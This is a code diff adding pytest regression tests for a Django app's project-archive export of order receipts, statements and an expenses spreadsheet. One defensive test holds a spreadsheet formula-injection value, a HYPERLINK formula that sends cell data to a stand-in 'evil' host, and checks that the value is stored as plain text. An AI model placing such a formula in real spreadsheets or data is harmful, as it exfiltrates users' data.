@@ -310,3 +310,353 @@ class TestSizeCap:
         job = Job.all_objects.get(pk=response.json()["id"])
         assert job.status == Job.Status.FAILED
         assert "archive limit" in job.error
+
+
+def _order_with_paperwork(project, *, number="1122137394908674", paid_on="2026-08-06"):
+    """An M8 order exactly as the app records one: the bank statement on the
+    `Payment`, the receipt scan on its `Purchase`, the items as `Expense`s on
+    that receipt — and NO `ExpenseAttachment` anywhere."""
+    from decimal import Decimal
+
+    from apps.finance.models import Payment, PaymentAttachment, Purchase, PurchaseAttachment
+
+    tenant = project.tenant
+    order = Payment.all_objects.create(
+        tenant=tenant,
+        project=project,
+        vendor="AliExpress",
+        paid_on=paid_on,
+        amount=Decimal("3030.72"),
+        currency="SAR",
+    )
+    purchase = Purchase.all_objects.create(
+        tenant=tenant,
+        payment=order,
+        vendor="AliExpress",
+        date=paid_on,
+        receipt_number=number,
+        total=Decimal("3030.72"),
+        currency="SAR",
+    )
+    PaymentAttachment.all_objects.create(
+        tenant=tenant,
+        payment=order,
+        storage_key=_store(f"test-statements/{number}.pdf", b"STATEMENT"),
+        filename="statement.pdf",
+        content_type="application/pdf",
+        size=9,
+    )
+    PurchaseAttachment.all_objects.create(
+        tenant=tenant,
+        purchase=purchase,
+        storage_key=_store(f"test-receipts/{number}.pdf", b"RECEIPT"),
+        filename="receipt.pdf",
+        content_type="application/pdf",
+        size=7,
+    )
+    expense = ExpenseFactory(
+        tenant=tenant, project=project, amount=Decimal("2958.03"), vendor="AliExpress"
+    )
+    expense.purchase = purchase
+    expense.save(update_fields=["purchase"])
+    return order, purchase, expense
+
+
+def _build(project, **kwargs):
+    with tenant_context(project.tenant_id):
+        archive_file, stats = build_project_archive(project=project, **kwargs)
+    try:
+        return archive_file.read(), stats
+    finally:
+        archive_file.close()
+
+
+class TestOrderPaperworkReachesTheArchive:
+    """Regression (reported on the Smart Shuttle project): the Expenses tab
+    listed 58 orders but `invoices/` held 3 folders, because the archive read
+    only the pre-M8 `ExpenseAttachment` table while every order's bank
+    statement and receipt scan live on `PaymentAttachment`/`PurchaseAttachment`
+    — the same bug `TestOrderPaperworkReachesTheAppendix` fixed in the report.
+    """
+
+    def test_statement_and_receipt_are_filed_under_their_order(self):
+        tenant = TenantFactory()
+        project = ProjectFactory(tenant=tenant, code="G-030")
+        _order_with_paperwork(project, number="A1", paid_on="2026-08-06")
+        _order_with_paperwork(project, number="B2", paid_on="2026-08-10")
+
+        zip_bytes, stats = _build(project, include_report=False)
+        names = _names(zip_bytes)
+        invoices = [n for n in names if "/invoices/" in n]
+
+        assert len(invoices) == 4
+        assert stats.file_count == 4
+        assert any(
+            n.startswith("G-030/invoices/order-001-2026-08-06-AliExpress/statement-")
+            for n in invoices
+        )
+        assert any(
+            n.startswith("G-030/invoices/order-002-2026-08-10-AliExpress/receipt-")
+            for n in invoices
+        )
+        with zipfile.ZipFile(io.BytesIO(zip_bytes)) as zf:
+            receipt = next(n for n in invoices if "order-001" in n and "/receipt-" in n)
+            assert zf.read(receipt) == b"RECEIPT"
+
+    def test_legacy_item_scan_joins_its_order_and_unlinked_ones_stand_alone(self):
+        from decimal import Decimal
+
+        from apps.finance.models import Purchase, PurchaseAttachment
+
+        tenant = TenantFactory()
+        project = ProjectFactory(tenant=tenant, code="G-031")
+        _, _, linked_item = _order_with_paperwork(project)
+        _invoice(linked_item, filename="old-scan.pdf")
+        standalone = ExpenseFactory(tenant=tenant, project=project, invoice_number="INV-9")
+        _invoice(standalone, filename="standalone.pdf")
+        # A receipt recorded for this project's item but not yet matched to a
+        # bank charge is still paperwork the auditor needs.
+        loose = Purchase.all_objects.create(
+            tenant=tenant,
+            date="2026-09-01",
+            receipt_number="R-77",
+            total=Decimal("5"),
+            currency="SAR",
+        )
+        PurchaseAttachment.all_objects.create(
+            tenant=tenant,
+            purchase=loose,
+            storage_key=_store("test-receipts/r77.pdf", b"R77"),
+            filename="r77.pdf",
+            content_type="application/pdf",
+            size=3,
+        )
+        loose_item = ExpenseFactory(tenant=tenant, project=project)
+        loose_item.purchase = loose
+        loose_item.save(update_fields=["purchase"])
+
+        names = _names(_build(project, include_report=False)[0])
+
+        assert any("/invoices/order-001-" in n and f"/item-{linked_item.id}-" in n for n in names)
+        assert any("/invoices/unlinked-expenses/" in n and "standalone" in n for n in names)
+        assert any("/invoices/unreconciled-receipts/" in n and "R-77" in n for n in names)
+
+    def test_other_projects_orders_are_not_included(self):
+        tenant = TenantFactory()
+        project = ProjectFactory(tenant=tenant, code="G-032")
+        other = ProjectFactory(tenant=tenant, code="G-033")
+        _order_with_paperwork(other)
+
+        names = _names(_build(project, include_report=False)[0])
+
+        assert not any("/invoices/" in n for n in names)
+
+
+class TestSpreadsheetAndReport:
+    def test_xlsx_has_one_order_row_per_charge_pointing_at_its_folder(self):
+        from openpyxl import load_workbook
+
+        tenant = TenantFactory()
+        project = ProjectFactory(tenant=tenant, code="G-040")
+        _order_with_paperwork(project, number="A1", paid_on="2026-08-06")
+        _order_with_paperwork(project, number="B2", paid_on="2026-08-10")
+
+        zip_bytes, _ = _build(project, include_report=False)
+        with zipfile.ZipFile(io.BytesIO(zip_bytes)) as zf:
+            wb = load_workbook(io.BytesIO(zf.read("G-040/expenses.xlsx")))
+
+        assert wb.sheetnames == ["Summary", "Orders", "Items"]
+        orders = list(wb["Orders"].iter_rows(min_row=2, values_only=True))
+        data_rows = [r for r in orders if isinstance(r[0], int)]
+        assert [r[0] for r in data_rows] == [1, 2]
+        assert data_rows[0][8] == "A1"
+        assert data_rows[0][11] == "on file"
+        assert data_rows[0][1].isoformat().startswith("2026-08-06")
+        totals = [r for r in orders if r[0] == "Total"]
+        assert totals and str(totals[0][3]).startswith("=SUBTOTAL(9,D2:D3)")
+        assert wb["Orders"].auto_filter.ref == "A1:O3"
+        assert data_rows[0][13] == "invoices/order-001-2026-08-06-AliExpress"
+        assert float(data_rows[0][3]) == 3030.72
+        items = [
+            r for r in wb["Items"].iter_rows(min_row=2, values_only=True) if isinstance(r[0], int)
+        ]
+        assert len(items) == 2
+        assert {r[0] for r in items} == {1, 2}
+
+    def test_report_pdf_is_included_by_default(self):
+        tenant = TenantFactory()
+        project = ProjectFactory(tenant=tenant, code="G-041")
+        _order_with_paperwork(project)
+
+        zip_bytes, stats = _build(project)
+
+        assert stats.report_included
+        with zipfile.ZipFile(io.BytesIO(zip_bytes)) as zf:
+            assert zf.read("G-041/G-041-report.pdf").startswith(b"%PDF")
+
+    def test_report_can_be_left_out(self):
+        tenant = TenantFactory()
+        project = ProjectFactory(tenant=tenant, code="G-042")
+        names = _names(_build(project, include_report=False)[0])
+        assert "G-042/G-042-report.pdf" not in names
+
+    def test_report_failure_is_noted_not_fatal(self, monkeypatch):
+        import apps.projects.report as report_module
+
+        def _boom(data):
+            raise RuntimeError("renderer exploded")
+
+        monkeypatch.setattr(report_module, "render_project_report_pdf", _boom)
+        tenant = TenantFactory()
+        project = ProjectFactory(tenant=tenant, code="G-043")
+        _project_document(project)
+
+        zip_bytes, stats = _build(project)
+
+        assert not stats.report_included
+        with zipfile.ZipFile(io.BytesIO(zip_bytes)) as zf:
+            assert "G-043/G-043-report.pdf" not in zf.namelist()
+            assert "renderer exploded" in zf.read("G-043/README.txt").decode()
+            assert any("/documents/" in n for n in zf.namelist())
+
+
+class TestReviewFindings:
+    """Code-review findings on the archive fix, each pinned by a test."""
+
+    def test_hostile_and_garbled_text_cannot_break_or_inject_into_the_sheet(self):
+        from openpyxl import load_workbook
+
+        tenant = TenantFactory()
+        project = ProjectFactory(tenant=tenant, code="G-050")
+        ExpenseFactory(
+            tenant=tenant,
+            project=project,
+            vendor='=HYPERLINK("http://evil/?"&A1,"x")',
+            description="pasted\x0bfrom\x0ca PDF",
+            invoice_number="=1+",
+        )
+
+        zip_bytes, _ = _build(project, include_report=False)
+        with zipfile.ZipFile(io.BytesIO(zip_bytes)) as zf:
+            wb = load_workbook(io.BytesIO(zf.read("G-050/expenses.xlsx")))
+
+        row = next(wb["Items"].iter_rows(min_row=2, max_row=2))
+        vendor, description, invoice = row[5], row[6], row[7]
+        assert vendor.data_type == "s" and vendor.value.startswith("=HYPERLINK")
+        assert invoice.data_type == "s" and invoice.value == "=1+"
+        assert description.value == "pastedfroma PDF"
+
+    def test_no_total_is_summed_across_currencies(self):
+        from decimal import Decimal
+
+        from openpyxl import load_workbook
+
+        tenant = TenantFactory()
+        project = ProjectFactory(tenant=tenant, code="G-051")
+        ExpenseFactory(tenant=tenant, project=project, amount=Decimal("10"), currency="SAR")
+        ExpenseFactory(tenant=tenant, project=project, amount=Decimal("10"), currency="USD")
+
+        zip_bytes, _ = _build(project, include_report=False)
+        with zipfile.ZipFile(io.BytesIO(zip_bytes)) as zf:
+            wb = load_workbook(io.BytesIO(zf.read("G-051/expenses.xlsx")))
+
+        cells = [c for row in wb["Items"].iter_rows(values_only=True) for c in row if c]
+        assert not any(isinstance(c, str) and c.startswith("=SUBTOTAL") for c in cells)
+        assert any(isinstance(c, str) and c.startswith("Mixed currencies") for c in cells)
+
+    def test_archive_report_is_rendered_without_embedded_scans(self, monkeypatch):
+        import apps.projects.services as services_module
+
+        seen = {}
+        real = services_module.resolve_project_report_data
+
+        def _spy(project, **kwargs):
+            seen.update(kwargs)
+            return real(project, **kwargs)
+
+        monkeypatch.setattr(services_module, "resolve_project_report_data", _spy)
+        tenant = TenantFactory()
+        project = ProjectFactory(tenant=tenant, code="G-052")
+
+        zip_bytes, _ = _build(project)
+
+        assert seen.get("include_invoice_scans") is False
+        with zipfile.ZipFile(io.BytesIO(zip_bytes)) as zf:
+            manifest = zf.read("G-052/manifest.csv").decode()
+        assert "G-052/G-052-report.pdf" in manifest
+
+    def test_report_and_archive_list_the_same_paperwork(self):
+        """The two exports must never disagree about what is on file —
+        including a receipt not yet matched to a bank charge."""
+        from decimal import Decimal
+
+        from apps.finance.models import Purchase, PurchaseAttachment
+        from apps.projects.services import resolve_project_report_data
+
+        tenant = TenantFactory()
+        project = ProjectFactory(tenant=tenant, code="G-053")
+        _, _, item = _order_with_paperwork(project)
+        _invoice(item, filename="old-scan.pdf")
+        loose = Purchase.all_objects.create(
+            tenant=tenant,
+            date="2026-09-01",
+            receipt_number="R-88",
+            total=Decimal("5"),
+            currency="SAR",
+        )
+        PurchaseAttachment.all_objects.create(
+            tenant=tenant,
+            purchase=loose,
+            storage_key=_store("test-receipts/r88.pdf", b"R88"),
+            filename="loose-receipt.pdf",
+            content_type="application/pdf",
+            size=3,
+        )
+        loose_item = ExpenseFactory(tenant=tenant, project=project)
+        loose_item.purchase = loose
+        loose_item.save(update_fields=["purchase"])
+
+        _, stats = _build(project, include_report=False)
+        with tenant_context(tenant.id):
+            data = resolve_project_report_data(project)
+
+        archived = sorted(r.filename for r in stats.rows if "/invoices/" in r.path)
+        reported = sorted(i.filename for i in data.invoices)
+        assert archived == reported
+        assert "loose-receipt.pdf" in {i.filename for i in data.orphan_invoices}
+
+    def test_order_with_no_paperwork_points_at_no_folder(self):
+        from decimal import Decimal
+
+        from openpyxl import load_workbook
+
+        from apps.finance.models import Payment
+
+        tenant = TenantFactory()
+        project = ProjectFactory(tenant=tenant, code="G-054")
+        Payment.all_objects.create(
+            tenant=tenant,
+            project=project,
+            vendor="Bare",
+            paid_on="2026-08-01",
+            amount=Decimal("1"),
+            currency="SAR",
+        )
+
+        zip_bytes, _ = _build(project, include_report=False)
+        with zipfile.ZipFile(io.BytesIO(zip_bytes)) as zf:
+            wb = load_workbook(io.BytesIO(zf.read("G-054/expenses.xlsx")))
+        order_row = next(wb["Orders"].iter_rows(min_row=2, max_row=2, values_only=True))
+        assert order_row[11] == "MISSING"
+        assert order_row[13] in (None, "")
+
+    def test_query_count_does_not_grow_with_orders(self, django_assert_max_num_queries):
+        tenant = TenantFactory()
+        project = ProjectFactory(tenant=tenant, code="G-055")
+        for n in range(5):
+            _order_with_paperwork(project, number=f"N{n}", paid_on=f"2026-08-0{n + 1}")
+
+        with tenant_context(tenant.id):
+            with django_assert_max_num_queries(30):
+                archive_file, _ = build_project_archive(project=project, include_report=False)
+        archive_file.close()
